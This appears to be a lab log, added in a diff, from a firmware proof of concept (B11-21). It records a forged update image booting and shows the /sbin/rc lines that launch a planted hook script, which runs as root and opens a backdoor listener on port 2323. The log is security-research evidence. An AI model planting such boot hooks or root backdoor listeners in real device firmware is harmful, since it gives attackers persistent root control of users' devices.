@@ -1,0 +1,23 @@
+=== B11-21 FORGED-ROOTFS BOOT BEGIN ===
+### [G] userland re-extracted from Program.forged_rootfs.bin, booted with the vendor /sbin/init
+hook script inside the image: -rwxr-xr-x    1       252 Dec 28 22:31 /usr/bin/b11_poc_hook.sh
+--- /sbin/rc, last 9 lines:
+# started by the forged update image (B11-21 PoC)
+/usr/bin/b11_poc_hook.sh &
+
+if [ -e /var/runtime/initme.sh ] 
+then
+    /var/runtime/initme.sh &
+else
+    initme.sh &
+fi
+--- marker written by the hook at boot:
+hook ran: Uid:	0	0	0	0 kernel=6.1.0-50-armmp
+--- listener started by the hook:
+tcp        0      0 :::2323                 :::*                    LISTEN      
+--- network (for the host-side connection):
+          inet addr:192.168.0.13  Bcast:192.168.0.255  Mask:255.255.255.0
+=== B11-21 BACKDOOR READY ===
+--- hook processes after the host-side connection:
+133
+=== B11-21 FORGED-ROOTFS BOOT END ===
